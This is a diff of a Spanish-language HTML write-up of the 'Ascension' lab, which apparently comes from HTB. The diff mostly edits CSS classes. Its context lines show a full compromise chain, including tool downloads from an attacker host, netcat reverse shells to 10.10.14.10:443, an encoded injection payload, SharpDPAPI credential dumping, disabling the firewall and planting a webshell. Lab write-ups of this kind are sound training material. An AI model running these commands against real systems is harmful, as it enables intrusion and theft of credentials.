@@ -1,7 +1,6 @@
 <!DOCTYPE html>
 <html><head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1">
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -421,7 +420,7 @@ Table: proxy
 </code></pre></div></div><br>
 
 <p class="plain-text">Apoyandonos de esta <a href="https://www.optiv.com/explore-optiv-insights/blog/mssql-agent-jobs-command-execution">investigacion</a> podemos crear un pequeño <code class="language-plaintext highlighter-rouge">script</code> en python que nos automatize una ejecucion de comandos solo a través de <code class="language-plaintext highlighter-rouge">jobs</code> donde sabemos que el usuario <code class="language-plaintext highlighter-rouge">daedalus_admin</code> que suplantamos tiene privilegios</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="c1">#!/usr/bin/python3
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight"><code><span class="c1">#!/usr/bin/python3
 </span><span class="o">import </span><span class="p">sys, random, string, requests
 
 </span><span class="o">if </span><span class="no">len</span><span class="p">(sys.argv) </span><span class="o">&lt; </span><span class="mi">2</span><span class="p">:
@@ -487,7 +486,7 @@ PS C:\Windows\System32&gt;</span>
 <h4 class="post-title">ASCENSION{N0_c0mm@nd_1s_saf3}</h4><br>
 
 <p class="plain-text">Usamos <a href="https://github.com/Kevin-Robertson/Inveigh">inveigh</a> para detectar trafico de todas peticiones que se hacen en esta red, en el output podemos encontrar algunas peticiones hacia <code class="language-plaintext highlighter-rouge">fin01.daedalus.local</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/Inveigh.ps1 </span><span class="c1">-o </span><span class="p">Inveigh.ps1
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/Inveigh.ps1 </span><span class="c1">-o </span><span class="p">Inveigh.ps1
 PS C:\ProgramData&gt; </span><span class="am">Import-Module </span><span class="p">.\Inveigh.ps1
 PS C:\ProgramData&gt; </span><span class="am">Invoke-Inveigh </span><span class="c1">-FileOutput </span><span class="p">Y
 [*] Inveigh 1.506 started at 2023-09-02T22:06:41
@@ -524,13 +523,13 @@ PS C:\ProgramData&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Puede que se trate de una tarea y aunque podriamos usar Seatbelt para enumerar las tareas antes necesitamos migrar a un proceso, para ello importamos <a href="https://github.com/EmpireProject/PSInject/">Invoke-PSInject</a></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/Invoke-PSInject.ps1 </span><span class="c1">-o </span><span class="p">Invoke-PSInject.ps1  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/Invoke-PSInject.ps1 </span><span class="c1">-o </span><span class="p">Invoke-PSInject.ps1  
 PS C:\ProgramData&gt; </span><span class="am">Import-Module </span><span class="p">.\Invoke-PSInject.ps1
 PS C:\ProgramData&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora necesitamos un proceso, igual que en otros casos usaremos <code class="language-plaintext highlighter-rouge">RunTimeBroker</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">Get-Process </span><span class="p">RunTimeBroker
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">Get-Process </span><span class="p">RunTimeBroker
 
 Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
 -------  ------    -----      -----     ------     --  -- -----------
@@ -547,7 +546,7 @@ YwBtAGQAIAAvAGMAIABDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABuAGUAdABjAGEAdAAuAGUA
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente ejecutamos en el pid <code class="language-plaintext highlighter-rouge">4992</code> que pertenece al proceso <code class="language-plaintext highlighter-rouge">RunTimeBroker</code> nuestro payload en <code class="language-plaintext highlighter-rouge">base64</code>, como resultado recibimos una nueva <code class="language-plaintext highlighter-rouge">powershell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">Invoke-PSInject </span><span class="c1">-Procid </span><span class="p">4992 </span><span class="c1">-PoshCode </span><span class="p">YwBtAGQAIAAvAGMAIABDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABuAGUAdABjAGEAdAAuAGUAeABlACAALQBlACAAcABvAHcAZQByAHMAaABlAGwAbAAgADEAMAAuADEAMAAuADEANAAuADQAIAA0ADQAMwA=  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">Invoke-PSInject </span><span class="c1">-Procid </span><span class="p">4992 </span><span class="c1">-PoshCode </span><span class="p">YwBtAGQAIAAvAGMAIABDADoAXABQAHIAbwBnAHIAYQBtAEQAYQB0AGEAXABuAGUAdABjAGEAdAAuAGUAeABlACAALQBlACAAcABvAHcAZQByAHMAaABlAGwAbAAgADEAMAAuADEAMAAuADEANAAuADQAIAA0ADQAMwA=  
 PS C:\ProgramData&gt;</span>
 </code></pre></div></div><br>
 
@@ -563,7 +562,7 @@ PS C:\Windows\System32&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Bajo el contexto de este proceso si que podremos enumerar las tareas con <a href="https://github.com/GhostPack/Seatbelt">Seatbelt</a>, encontramos una llamada <code class="language-plaintext highlighter-rouge">AutochkTask</code> la cual intenta cargar lo que hay en <code class="language-plaintext highlighter-rouge">\\fin01\invoices</code> sin embargo en el propio comando nos muestra <code class="language-plaintext highlighter-rouge">credenciales</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/Seatbelt.exe </span><span class="c1">-o </span><span class="p">Seatbelt.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/Seatbelt.exe </span><span class="c1">-o </span><span class="p">Seatbelt.exe
 PS C:\ProgramData&gt; </span><span class="am">.\Seatbelt.exe </span><span class="p">ScheduledTasks
 
 
@@ -653,7 +652,7 @@ PS C:\ProgramData&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Antes de seguir crearemos un <code class="language-plaintext highlighter-rouge">proxy</code> para poder tener conexion con los equipos del dominio, para esto podemos usar <a href="https://github.com/nicocha30/ligolo-ng/">ligolo-ng</a> usando el <code class="language-plaintext highlighter-rouge">agent</code> para conectarnos a nuestro equipo por el puerto <code class="language-plaintext highlighter-rouge">8888</code> el cual podemos indicar en el <code class="language-plaintext highlighter-rouge">proxy</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/agent.exe </span><span class="c1">-o </span><span class="p">agent.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/agent.exe </span><span class="c1">-o </span><span class="p">agent.exe
 PS C:\ProgramData&gt; </span><span class="am">.\agent.exe </span><span class="c1">-connect </span><span class="p">10.10.14.10:8888 </span><span class="c1">-ignore-cert  </span>
 </code></pre></div></div><br>
 
@@ -710,7 +709,7 @@ rtt min/avg/max/mdev = 176.552/176.552/176.552/0.000 ms</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Volviendo a <code class="language-plaintext highlighter-rouge">WEB01</code>, si miramos los administradores locales encontramos al usuario <code class="language-plaintext highlighter-rouge">billing_user</code> a nivel de dominio, y este usuario es de quien tenemos la contraseña</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">net </span><span class="p">localgroup Administrators
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">net </span><span class="p">localgroup Administrators
 
 Alias name     Administrators
 Comment        Administrators have complete and unrestricted access to the computer/domain  
@@ -759,7 +758,7 @@ PS C:\Users\Administrator\Documents&gt;</span>
 <h4 class="post-title">ASCENSION{15nT_dPaP1_s3cuRe?}</h4><br>
 
 <p class="plain-text">Subimos <a href="https://github.com/GhostPack/SharpDPAPI">SharpDPAPI</a> para dumpear credenciales, para ello le pasearemos la contraseña que tenemos, asi obtenemos la contraseña del usuario <code class="language-plaintext highlighter-rouge">svc_backup</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">upload </span><span class="p">SharpDPAPI.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">upload </span><span class="p">SharpDPAPI.exe
 </span><span class="az">
 Info: Uploading SharpDPAPI.exe to C:\Users\Administrator\Documents\SharpDPAPI.exe
 </span><span class="sa">
@@ -863,7 +862,7 @@ PS C:\Users\svc_backup.DAEDALUS\Documents&gt;</span>
 <h4 class="post-title">ASCENSION{0G_adm1ni5tR@tor}</h4><br>
 
 <p class="plain-text">Podemos usar <a href="https://github.com/carlospolop/PEASS-ng/tree/master/winPEAS">winpeas.exe</a> para enumerar la maquina, lo subimos y lo ejecutamos</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\svc_backup.DAEDALUS\Documents&gt; </span><span class="am">upload </span><span class="p">winpeas.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\svc_backup.DAEDALUS\Documents&gt; </span><span class="am">upload </span><span class="p">winpeas.exe
 </span><span class="az">
 Info: Uploading winpeas.exe to C:\Users\svc_backup.DAEDALUS\Documents\winpeas.exe  
 </span><span class="sa">
@@ -882,7 +881,7 @@ PS C:\Users\svc_backup.DAEDALUS\Documents&gt; </span><span class="am">.\winpeas.
 </code></pre></div></div><br>
 
 <p class="plain-text">Cambiamos a la unidad <code class="language-plaintext highlighter-rouge">E:</code> donde despues de navegar entre directorios vemos un archivo <code class="language-plaintext highlighter-rouge">Users.txt</code> que nos muestra credenciales para el usuario <code class="language-plaintext highlighter-rouge">Administrator</code></p><p>
-</p><div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\svc_backup.DAEDALUS\Documents&gt; </span><span class="am">E:</span><span class="p">
+</p><div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\svc_backup.DAEDALUS\Documents&gt; </span><span class="am">E:</span><span class="p">
 PS E:\&gt; </span><span class="am">dir</span><span class="p">
 
     Directory: E:\
@@ -971,7 +970,7 @@ PS C:\Users\Administrator\Documents&gt;</span>
 <h4 class="post-title">ASCENSION{n0t_so_s3cR3t_H1sToRy}</h4><br>
 
 <p class="plain-text">Ya como administradores del dominio en el equipo <code class="language-plaintext highlighter-rouge">DC1</code> ademas de la interfaz del dominio nos encontramos con otra interfaz de red que es la <code class="language-plaintext highlighter-rouge">192.168.11.0/24</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">ipconfig</span><span class="p">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">ipconfig</span><span class="p">
 
 Windows IP Configuration
 
@@ -995,7 +994,7 @@ PS C:\Users\Administrator\Documents&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Enumerando un poco logramos encontrar la razon, y es que ademas del <code class="language-plaintext highlighter-rouge">dominio</code> <code class="language-plaintext highlighter-rouge">daedalus.local</code> comprometido existe otro que se nombra <code class="language-plaintext highlighter-rouge">megaairline.local</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">Import-Module </span><span class="p">.\PowerView.ps1  
 PS C:\Users\Administrator\Documents&gt; </span><span class="am">Invoke-MapDomainTrust</span><span class="p">
 
 SourceName      : daedalus.local
@@ -1016,7 +1015,7 @@ PS C:\Users\Administrator\Documents&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Despues simplemente enviamos la conexion desde <code class="language-plaintext highlighter-rouge">DC1</code> a <code class="language-plaintext highlighter-rouge">WEB01</code> por el puerto 8888</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">.\agent.exe </span><span class="c1">-connect </span><span class="p">192.168.10.39:8888 </span><span class="c1">-ignore-cert  </span>
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">.\agent.exe </span><span class="c1">-connect </span><span class="p">192.168.10.39:8888 </span><span class="c1">-ignore-cert  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente recibimos una <code class="language-plaintext highlighter-rouge">sesion</code> que recibimos en <code class="language-plaintext highlighter-rouge">ligolo</code> y procedemos a iniciarla</p>
@@ -1160,7 +1159,7 @@ Session completed.</span>
 <a href="/endgames/ascension/16.png" target="_blank"><div><p><img src="/endgames/ascension/16.png"></p></div></a>
 
 <p class="plain-text">Para montar un servidor http en el <code class="language-plaintext highlighter-rouge">DC1</code> que tiene conexion directa con el otro dominio primero subiremos un msi de <a href="https://www.python.org/downloads/release/python-340/">python</a> y lo instalaremos para poder usarlo</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">upload </span><span class="p">python-3.4.4.amd64.msi
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">upload </span><span class="p">python-3.4.4.amd64.msi
 </span><span class="az">
 Info: Uploading python-3.4.4.amd64.msi to C:\Users\Administrator\Documents\python-3.4.4.amd64.msi  
 </span><span class="sa">
@@ -1175,12 +1174,12 @@ PS C:\Users\Administrator\Documents&gt;</span>
 <a href="/endgames/ascension/15.png" target="_blank"><div><p><img src="/endgames/ascension/15.png"></p></div></a>
 
 <p class="plain-text">Tenemos otra limitacion y es el <code class="language-plaintext highlighter-rouge">firewall</code> pero podemos deshabilitarlo facilmente</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">Set-NetFirewallProfile </span><span class="c1">-Profile </span><span class="p">Domain,Public,Private </span><span class="c1">-Enabled </span><span class="p">False  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">Set-NetFirewallProfile </span><span class="c1">-Profile </span><span class="p">Domain,Public,Private </span><span class="c1">-Enabled </span><span class="p">False  
 PS C:\Users\Administrator\Documents&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora subiremos el <code class="language-plaintext highlighter-rouge">netcat.exe</code> para que se comparta con el servidor <code class="language-plaintext highlighter-rouge">http</code> creado</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">upload </span><span class="p">netcat.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">upload </span><span class="p">netcat.exe
 </span><span class="az">
 Info: Uploading netcat.exe to C:\Users\Administrator\Documents\netcat.exe  
 </span><span class="sa">
@@ -1197,17 +1196,17 @@ PS C:\Users\Administrator\Documents&gt;</span>
 <a href="/endgames/ascension/17.png" target="_blank"><div><p><img src="/endgames/ascension/17.png"></p></div></a>
 
 <p class="plain-text">Al hacerlo recibimos una peticion en el servidor <code class="language-plaintext highlighter-rouge">http</code> montado, significa que el compilado de <code class="language-plaintext highlighter-rouge">netcat.exe</code> se ha guardado en la maquina victima correctamente</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">python</span><span class="c1"> -m </span><span class="p">http.server 80  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">python</span><span class="c1"> -m </span><span class="p">http.server 80  
 Serving HTTP on 0.0.0.0 port 80 ...
 192.168.11.210 - - "GET /netcat.exe HTTP/1.1" 200 -</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para poder enviarnos una revshell usaremos <code class="language-plaintext highlighter-rouge">netsh</code> para redirigir el trafico en el puerto <code class="language-plaintext highlighter-rouge">4444</code> del <code class="language-plaintext highlighter-rouge">DC1</code> a <code class="language-plaintext highlighter-rouge">WEB01</code> y de WEB01 a nuestro equipo por el mismo puerto</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">netsh </span><span class="p">interface portproxy add v4tov4 listenaddress=192.168.11.6 listenport=4444 connectaddress=192.168.10.39 connectport=4444  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">netsh </span><span class="p">interface portproxy add v4tov4 listenaddress=192.168.11.6 listenport=4444 connectaddress=192.168.10.39 connectport=4444  
 PS C:\Users\Administrator\Documents&gt;</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">netsh </span><span class="p">interface portproxy add v4tov4 listenaddress=192.168.10.39 listenport=4444 connectaddress=10.10.14.10 connectport=4444  
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">netsh </span><span class="p">interface portproxy add v4tov4 listenaddress=192.168.10.39 listenport=4444 connectaddress=10.10.14.10 connectport=4444  
 PS C:\Users\Administrator\Documents&gt;</span>
 </code></pre></div></div><br>
 
@@ -1228,7 +1227,7 @@ PS C:\Users\elliot&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En el directorio de descargas podemos encontrar el instlador de <code class="language-plaintext highlighter-rouge">Slack</code>, esto realmente es una pequeña pista ya que despues de enumerar podemos encontrar dentro de <code class="language-plaintext highlighter-rouge">Chrome</code> una db con el nombre <code class="language-plaintext highlighter-rouge">7</code> que copiaremos a <code class="language-plaintext highlighter-rouge">C:\ProgramData</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\elliot\Downloads&gt; </span><span class="am">dir</span><span class="p">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\elliot\Downloads&gt; </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\elliot\Downloads
 
@@ -1239,7 +1238,7 @@ Mode                LastWriteTime         Length Name
 PS C:\Users\elliot\Downloads&gt;</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\elliot\AppData\Local\Google\Chrome\User Data\Default\IndexedDB\https_app.slack.com_0.indexeddb.blob\1\00&gt; </span><span class="am">dir</span><span class="p">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\elliot\AppData\Local\Google\Chrome\User Data\Default\IndexedDB\https_app.slack.com_0.indexeddb.blob\1\00&gt; </span><span class="am">dir</span><span class="p">
 
     Directory: C:\Users\elliot\AppData\Local\Google\Chrome\User Data\Default\IndexedDB\https_app.slack.com_0.indexeddb.blob\1\00
 
@@ -1252,7 +1251,7 @@ PS C:\Users\elliot\AppData\Local\Google\Chrome\User Data\Default\IndexedDB\https
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos usar <a href="https://www.powershellgallery.com/packages/PowerSploit/1.0.0.0/Content/ReverseEngineering%5CGet-Strings.ps1">Get-Strings</a> para buscar cadenas de texto, la ultima linea llama la atencion ya que habla de <code class="language-plaintext highlighter-rouge">elliot</code> como cuenta <code class="language-plaintext highlighter-rouge">admin</code> y nos da una contraseña</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">Import-Module </span><span class="p">.\Get-Strings.ps1
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">Import-Module </span><span class="p">.\Get-Strings.ps1
 PS C:\ProgramData&gt; </span><span class="am">Get-Strings </span><span class="p">7 | </span><span class="am">Select-String </span><span class="p">password
 
 needs_initial_password_setF"
@@ -1265,7 +1264,7 @@ PS C:\ProgramData&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Mirando los administradores locales si que encontramos a <code class="language-plaintext highlighter-rouge">elliot</code> pero a nivel local y no de <code class="language-plaintext highlighter-rouge">dominio</code> asi que aunque somos el usuario elliot no nos servira de nada</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">net </span><span class="p">localgroup Administrators
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">net </span><span class="p">localgroup Administrators
 
 Alias name     Administrators
 Comment        Administrators have complete and unrestricted access to the computer/domain  
@@ -1294,7 +1293,7 @@ PS C:\ProgramData&gt;</span>
 <a href="/endgames/ascension/18.png" target="_blank"><div><p><img src="/endgames/ascension/18.png"></p></div></a>
 
 <p class="plain-text">Nuevamente usaremos <a href="https://github.com/GhostPack/SharpDPAPI">SharpDPAPI</a> donde logramos encontrar la contraseña del usuario <code class="language-plaintext highlighter-rouge">Administrator</code> en <code class="language-plaintext highlighter-rouge">MS01</code> probablemente solo de manera local</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\elliot.MS01\Desktop&gt; </span><span class="am">curl </span><span class="p">192.168.11.6/SharpDPAPI.exe </span><span class="c1">-o </span><span class="p">SharpDPAPI.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\elliot.MS01\Desktop&gt; </span><span class="am">curl </span><span class="p">192.168.11.6/SharpDPAPI.exe </span><span class="c1">-o </span><span class="p">SharpDPAPI.exe
 PS C:\Users\elliot.MS01\Desktop&gt; </span><span class="am">.\SharpDPAPI.exe </span><span class="p">machinetriage
 
   __                 _   _       _ ___
@@ -1519,7 +1518,7 @@ PS C:\Users\Administrator\Documents&gt;</span>
 <h4 class="post-title">CredEnum - Administrator WEB01</h4><br>
 
 <p class="plain-text">Volviendo a la primera shell que teniamos si con <a href="https://github.com/GhostPack/Seatbelt">Seatbelt</a> enumeramos credenciales encontramos la contraseña de <code class="language-plaintext highlighter-rouge">sa</code> probablemente para conectarse a <code class="language-plaintext highlighter-rouge">mssql</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">.\Seatbelt.exe </span><span class="p">credenum
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">.\Seatbelt.exe </span><span class="p">credenum
 
 
                         %&amp;&amp;@@@&amp;&amp;                                                                                  
@@ -1600,7 +1599,7 @@ PS C:\Windows\System32&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ser una cuenta de servicio este usuario tiene el <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> habilitado que nos permite suplantar a otros usuarios, incluso <code class="language-plaintext highlighter-rouge">nt authority\system</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Windows\System32&gt; </span><span class="am">whoami </span><span class="p">/priv
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Windows\System32&gt; </span><span class="am">whoami </span><span class="p">/priv
 
 PRIVILEGES INFORMATION
 ----------------------
@@ -1618,7 +1617,7 @@ PS C:\Windows\System32&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Descargamos <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG</a> y ejecutamos nuevamente netcat para enviar una shell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/JuicyPotatoNG.exe </span><span class="c1">-o </span><span class="p">JuicyPotatoNG.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">10.10.14.10/JuicyPotatoNG.exe </span><span class="c1">-o </span><span class="p">JuicyPotatoNG.exe
 PS C:\ProgramData&gt; </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t </span><span class="p">* </span><span class="c1">-p </span><span class="p">C:\ProgramData\netcat.exe </span><span class="c1">-a </span><span class="az">'-e powershell 10.10.14.10 443' </span><span class="p"> 
 
 	 JuicyPotatoNG
@@ -1653,7 +1652,7 @@ PS C:\&gt;</span>
 <h4 class="post-title">Machine Credentials - Administrator DC1</h4><br>
 
 <p class="plain-text">Antes en WEB01 usabamos <a href="https://github.com/GhostPack/SharpDPAPI">SharpDPAPI</a> para buscar credenciales pero si buscamos credenciales de maquinas, encontramos las de <code class="language-plaintext highlighter-rouge">Administrator</code> a nivel de dominio</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">.\SharpDPAPI.exe </span><span class="p">machinecredentials
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\Users\Administrator\Documents&gt; </span><span class="am">.\SharpDPAPI.exe </span><span class="p">machinecredentials
 
   __                 _   _       _ ___
  (_  |_   _. ._ ._  | \ |_) /\  |_) |
@@ -1745,7 +1744,7 @@ PS C:\Users\Administrator\Documents&gt;</span>
 <h4 class="post-title">IIS Account Service - Administrator MS01</h4><br>
 
 <p class="plain-text">Volviendo a la revshell como <code class="language-plaintext highlighter-rouge">elliot en MS01</code>, sabemos que la web es un <code class="language-plaintext highlighter-rouge">IIS</code> por lo que deberia correr <code class="language-plaintext highlighter-rouge">aspx</code>, podemos subir una <a href="https://github.com/tennc/webshell/blob/master/fuzzdb-webshell/asp/cmd.aspx">webshell</a> al directorio principal</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\inetpub\wwwroot&gt; </span><span class="am">whoami</span><span class="p">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\inetpub\wwwroot&gt; </span><span class="am">whoami</span><span class="p">
 megaairline\elliot
 PS C:\inetpub\wwwroot&gt; </span><span class="am">curl </span><span class="p">192.168.11.6/cmd.aspx </span><span class="c1">-o </span><span class="p">cmd.aspx  
 PS C:\inetpub\wwwroot&gt;</span>
@@ -1772,7 +1771,7 @@ PS C:\windows\system32\inetsrv&gt;</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ser una cuenta de servicio este usuario tiene el <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> habilitado que nos permite suplantar a otros usuarios, incluso <code class="language-plaintext highlighter-rouge">nt authority\system</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\windows\system32\inetsrv&gt; </span><span class="am">whoami </span><span class="p">/priv
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\windows\system32\inetsrv&gt; </span><span class="am">whoami </span><span class="p">/priv
 
 PRIVILEGES INFORMATION
 ----------------------
@@ -1791,7 +1790,7 @@ PS C:\windows\system32\inetsrv&gt;</span>
 </code></pre></div></div><br>
